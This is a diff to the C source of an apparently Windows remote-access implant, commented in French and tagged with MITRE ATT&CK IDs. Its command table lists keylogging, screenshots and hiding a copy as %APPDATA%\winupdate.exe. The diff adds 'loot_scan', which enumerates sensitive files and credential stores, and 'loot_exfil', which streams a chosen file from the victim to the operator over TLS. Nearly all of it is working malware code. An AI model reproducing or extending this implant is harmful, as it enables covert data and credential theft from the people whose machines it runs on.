@@ -28,6 +28,8 @@
  *   keylog_stop          — arrête le keylogger (T1056.001)
  *   keylog_dump          — récupère les frappes capturées (T1056.001)
  *   screenshot [path]    — capture d'écran -> PNG sur la cible (T1113)
+ *   loot_scan            — liste les fichiers sensibles (T1005/T1555)
+ *   loot_exfil <path>    — exfiltre un fichier via TLS (T1005)
  *   masquerade_install   — copie vers %APPDATA%\winupdate.exe, cache (T1036.003)
  *   masquerade_remove    — supprime la copie masquee
  *   masquerade_status    — etat de la copie masquee
@@ -67,6 +69,7 @@
 #endif
 
 #include "../payloads/keylog.h"
+#include "../payloads/loot.h"
 #include "../payloads/masquerade.h"
 #include "../payloads/persist.h"
 #include "../payloads/screenshot.h"
@@ -444,6 +447,77 @@ int main(void) {
                 int out_len = (int)strlen(msg);
                 memcpy(buf, msg, out_len);
                 SEND_REPLY(c, buf, out_len);
+                continue;
+            }
+
+            /* loot_scan — liste les fichiers sensibles (T1005/T1555) */
+            if (strcmp(cmd, "loot_scan") == 0) {
+#ifdef _WIN32
+                char *report = loot_scan();
+                int out_len;
+                if (report) {
+                    out_len = (int)strlen(report);
+                    if (out_len > BUFFER_SIZE - 5)
+                        out_len = BUFFER_SIZE - 5;
+                    memcpy(buf, report, out_len);
+                    free(report);
+                } else {
+                    const char *e = "[loot] scan failed\r\n";
+                    out_len = (int)strlen(e);
+                    memcpy(buf, e, out_len);
+                }
+#else
+                const char *msg = "[loot] not supported on this platform\r\n";
+                int out_len = (int)strlen(msg);
+                memcpy(buf, msg, out_len);
+#endif
+                SEND_REPLY(c, buf, out_len);
+                continue;
+            }
+
+            /* loot_exfil <path> — exfiltre un fichier via TLS (T1005) */
+            if (strncmp(cmd, "loot_exfil ", 11) == 0) {
+#ifdef _WIN32
+                const char *fpath = cmd + 11;
+                long raw_size = 0;
+                const char *err_msg = NULL;
+                unsigned char *raw = loot_exfil(fpath, &raw_size, &err_msg);
+
+                if (raw != NULL && raw_size > 0) {
+                    /* Extrait le nom de fichier depuis le chemin */
+                    const char *fname = strrchr(fpath, '\\');
+                    if (!fname)
+                        fname = strrchr(fpath, '/');
+                    fname = fname ? fname + 1 : fpath;
+
+                    int hdr_len = snprintf(buf, BUFFER_SIZE,
+                                           "FILE:%s:%ld\n", fname, raw_size);
+                    tls_send(c, buf, hdr_len);
+
+                    long sent = 0;
+                    while (sent < raw_size) {
+                        int chunk = (raw_size - sent > BUFFER_SIZE)
+                                        ? BUFFER_SIZE : (int)(raw_size - sent);
+                        if (tls_send(c, raw + sent, chunk) <= 0)
+                            break;
+                        sent += chunk;
+                    }
+                    free(raw);
+                    memcpy(buf, "\x00END", 4);
+                    tls_send(c, buf, 4);
+                } else {
+                    const char *m = err_msg ? err_msg
+                                            : "[loot] exfil error\r\n";
+                    int out_len = (int)strlen(m);
+                    memcpy(buf, m, out_len);
+                    SEND_REPLY(c, buf, out_len);
+                }
+#else
+                const char *msg = "[loot] not supported on this platform\r\n";
+                int out_len = (int)strlen(msg);
+                memcpy(buf, msg, out_len);
+                SEND_REPLY(c, buf, out_len);
+#endif
                 continue;
             }
 
